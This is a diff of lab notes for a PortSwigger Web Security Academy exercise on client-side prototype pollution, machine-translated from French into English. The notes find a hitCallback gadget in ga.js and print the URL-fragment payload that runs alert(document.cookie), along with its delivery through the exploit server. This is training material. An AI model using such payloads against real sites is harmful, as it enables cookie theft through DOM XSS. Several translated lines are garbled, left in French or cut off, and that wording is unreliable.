@@ -1,32 +1,51 @@
 ---
+description: >-
+  Client-Side Prototype Pollution in Third-Party Libraries notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Client-Side Prototype Pollution in Third-Party Libraries
 
-# Prototype pollution côté client dans des bibliothèques tierces
-
-### Client-side prototype pollution in third-party libraries
+### Client-side Prototype Pollution in Third-party Libraries
 
 {% embed url="https://portswigger.net/web-security/prototype-pollution/client-side/lab-prototype-pollution-client-side-prototype-pollution-in-third-party-libraries" %}
 
-#### Contexte du laboratoire
+#### Lab Context
 
-Ce laboratoire est vulnérable à une **DOM XSS via une prototype pollution côté client**.\
-La particularité ici est que le **gadget vulnérable se trouve dans une bibliothèque JavaScript tierce**, dont le code est **minifié**, ce qui rend l’analyse manuelle plus complexe.
+This lab is vulnerable to a **DOM XSS via a client-side pollution prototype**. \
+The particularity here is that the vulnerable **gadget is located in a third-party JavaScript library**, whose code is **minified**, making manual analysis more complex.
 
-Le laboratoire s’inspire de vulnérabilités réelles mises en évidence par **PortSwigger Research**, notamment dans l’article _Widespread prototype pollution gadgets_ de **Gareth Heyes**.
+The lab is inspired by real vulnerabilities highlighted by **PortSwigger Research**, notably in the article  Widespread prototype pollution gadgets  by **Gareth Heyes**.
 
-Objectif final :\
-**Exécuter `alert(document.cookie)` dans le navigateur de la victime**, en utilisant le serveur d’exploit fourni.
+Final objective:\
+** Run `alert(document.cookie)` in the victim's browser**, using the provided exploit server.
 
-### Approche recommandée : attaque automatique avec DOM Invader
+### Recommended Approach: Automatic Attack with DOM Invader
 
-#### Activation de DOM Invader
+#### Activation De DOM Invader
 
-1. Ouvrir le navigateur intégré à **Burp Suite**.
+1. Open the built-in browser to **Burp Suite**.
 
 <figure><img src="../../.gitbook/assets/image (91).png" alt=""><figcaption></figcaption></figure>
 
-* Vérifier que l’extension **DOM Invader** est active.
+* Check that the **DOM Invader** extension is active.
 
 <figure><img src="../../.gitbook/assets/image (92).png" alt=""><figcaption></figcaption></figure>
 
@@ -37,42 +56,42 @@ Activer :
 
 <figure><img src="../../.gitbook/assets/image (93).png" alt=""><figcaption></figcaption></figure>
 
-#### Identification de la source vulnérable
+#### Identification of the Vulnerable Source
 
-* Dans l’onglet **DOM Invader**, une **source de prototype pollution** est automatiquement détectée.
-* DOM Invader indique que la pollution est possible via le **fragment URL (`#`)**, et non via les paramètres classiques (`?`).
+* In the **DOM Invader** tab, a **source of prototype pollution** is automatically detected.
+* DOM Invader indicates that pollution is possible via the ** URLfragment (`#`)**, and not via conventional settings (`?`).
 
 <figure><img src="../../.gitbook/assets/image (94).png" alt=""><figcaption></figcaption></figure>
 
-#### Recherche automatique de gadgets
+#### Recherche Automatique De Gadgets
 
 1. Lancer **Scan for gadgets** depuis DOM Invader.
 
 <figure><img src="../../.gitbook/assets/image (95).png" alt=""><figcaption></figcaption></figure>
 
-Un gadget exploitable est identifié dans une bibliothèque tierce.
+An exploitable gadget is identified in a third-party library.
 
-En cliquant sur **Exploit**, DOM Invader confirme l’exécution avec un `alert(1)`.
+By clicking **Exploit**, DOM Invader confirms execution with a `alert(1)`.
 
 <figure><img src="../../.gitbook/assets/image (97).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/image (96).png" alt=""><figcaption></figcaption></figure>
 
-#### Payload final (document.cookie)
+#### Payload Final (document.cookie)
 
-Payload identifié par DOM Invader :
+Payload identified by DOM Invader:
 
 ```javascript
 #constructor[prototype][hitCallback]=alert%28document.cookie%29
 ```
 
-Ce payload déclenche bien l’alerte contenant les cookies
+This payload triggers the alert containing cookies
 
 <figure><img src="../../.gitbook/assets/image (98).png" alt=""><figcaption></figcaption></figure>
 
-#### Livraison de l’exploit à la victime
+#### Delivery of Exploit to the Victim
 
-À l’aide du **serveur d’exploit**, on envoie le code suivant :
+The following code is sent with the **server operating**:
 
 ```javascript
 <script>
@@ -80,20 +99,20 @@ Ce payload déclenche bien l’alerte contenant les cookies
 </script>
 ```
 
-Lorsque la victime charge la page, le JavaScript est exécuté dans son navigateur
+When the victim loads the page, JavaScript is executed in its browser
 
-### Approche manuelle (analyse approfondie)
+### Manual Approach (detailed Analysis)
 
-#### Tentatives de pollution classiques (échec)
+#### Conventional Pollution Attempts (failure)
 
-Les payloads suivants **ne fonctionnent pas** :
+The following payloads ** do not work**:
 
 ```bash
 /?__proto__[foo]=bar
 /?__proto__.foo=bar
 ```
 
-Résultat
+Result
 
 ```javascript
 console.log({}.foo); // undefined
@@ -101,36 +120,36 @@ console.log({}.foo); // undefined
 
 <figure><img src="../../.gitbook/assets/image (99).png" alt=""><figcaption></figcaption></figure>
 
-#### Pollution via le fragment URL (succès)
+#### Pollution via URL Fragment (success)
 
-En revanche, la pollution **fonctionne avec `#`** :
+However, the pollution ** works with `#`**:
 
 ```javascript
 #__proto__[foo]=bar
 #__proto__.foo=bar
 ```
 
-Cela indique que la source vulnérable consomme le fragment de l’URL
+This indicates that the vulnerable source consumes the URL fragment
 
 <figure><img src="../../.gitbook/assets/image (100).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### Analyse de la bibliothèque tierce
+#### Third-party Library Analysis
 
-* Un fichier volumineux est chargé :
+* A large file is loaded:
 
 /resources/js/ga.js
 
-Environ 3000 lignes, code minifié.
+About 3000 lines, minified code.
 
-* Ce fichier contient un callback nommé hitCallback, utilisé sans vérification stricte.
+* This file contains a callback called hitCallback, used without strict verification.
 
 <figure><img src="../../.gitbook/assets/image (101).png" alt=""><figcaption></figcaption></figure>
 
-### Identification manuelle du gadget
+### Identification Manuelle Du Gadget
 
-#### Technique de traçage avec `Object.defineProperty`
+#### Tracing Technique with `Object.defineProperty`
 
-Pour repérer les propriétés lues sur `Object.prototype`, on injecte :
+To find the properties read on `Object.prototype`, we inject:
 
 ```javascript
 Object.defineProperty(Object.prototype, 'YOUR-PROPERTY', {
@@ -141,11 +160,11 @@ Object.defineProperty(Object.prototype, 'YOUR-PROPERTY', {
 })
 ```
 
-#### Mise en pause de l’exécution JavaScript
+#### Stopping JavaScript Execution
 
 <figure><img src="../../.gitbook/assets/image (102).png" alt=""><figcaption></figcaption></figure>
 
-En interceptant la réponse HTML, on injecte :
+By intercepting the HTML response, we inject:
 
 ```javascript
 <script>
@@ -155,13 +174,13 @@ En interceptant la réponse HTML, on injecte :
 
 <figure><img src="../../.gitbook/assets/image (103).png" alt=""><figcaption></figcaption></figure>
 
-Le navigateur s’arrête sur **“paused on debugger statement”**, ce qui permet d’analyser la pile d’appels.
+The browser stops on **
 
 <figure><img src="../../.gitbook/assets/image (104).png" alt=""><figcaption></figcaption></figure>
 
-#### Test de propriétés candidates
+#### Test of Candidate Properties
 
-Exemple avec une propriété non exploitable
+Example with untapped property
 
 ```javascript
 Object.defineProperty(Object.prototype, 'anonymizeIp', {
@@ -172,13 +191,13 @@ Object.defineProperty(Object.prototype, 'anonymizeIp', {
 })
 ```
 
-Aucune trace intéressante.
+No interesting trace.
 
 <figure><img src="../../.gitbook/assets/image (106).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/image (105).png" alt=""><figcaption></figcaption></figure>
 
-#### Découverte du gadget valide : `hitCallback`
+#### Valid Gadget Discovery: `hitCallback`
 
 ```javascript
 Object.defineProperty(Object.prototype, 'hitCallback', {
@@ -189,12 +208,12 @@ Object.defineProperty(Object.prototype, 'hitCallback', {
 })
 ```
 
-Résultat :
+Outcome:
 
-* `console.trace()` révèle une chaîne d’appels provenant de `ga.js`
-* La propriété est bien **lue et exécutée comme fonction**
+* `console.trace()` reveals a string of calls from `ga.js`
+* The property is well **read and executed as function**
 
-Ce comportement confirme que `hitCallback` est invoqué comme callback JavaScript
+This behavior confirms that `hitCallback` is invoked as JavaScript callback
 
 ```javascript
 console.trace() debugger eval code:3:17
@@ -216,7 +235,7 @@ console.trace() debugger eval code:3:17
 
 <figure><img src="../../.gitbook/assets/image (107).png" alt=""><figcaption></figcaption></figure>
 
-Ce comportement confirme que `hitCallback` est invoqué comme callback JavaScript
+This behavior confirms that `hitCallback` is invoked as JavaScript callback
 
 ```javascript
 Uncaught ReferenceError: polluted is not defined
@@ -225,7 +244,7 @@ Uncaught ReferenceError: polluted is not defined
 
 <figure><img src="../../.gitbook/assets/image (108).png" alt=""><figcaption></figcaption></figure>
 
-* Le gadget `hitCallback` permet une **exécution JavaScript arbitraire**, menant à une **DOM XSS**.
+* The `hitCallback` gadget allows an arbitrary ** JavaScript execution**, leading to a **DOM XSS**.
 
 ```javascript
 Zc.prototype.stopPropagation = function () {
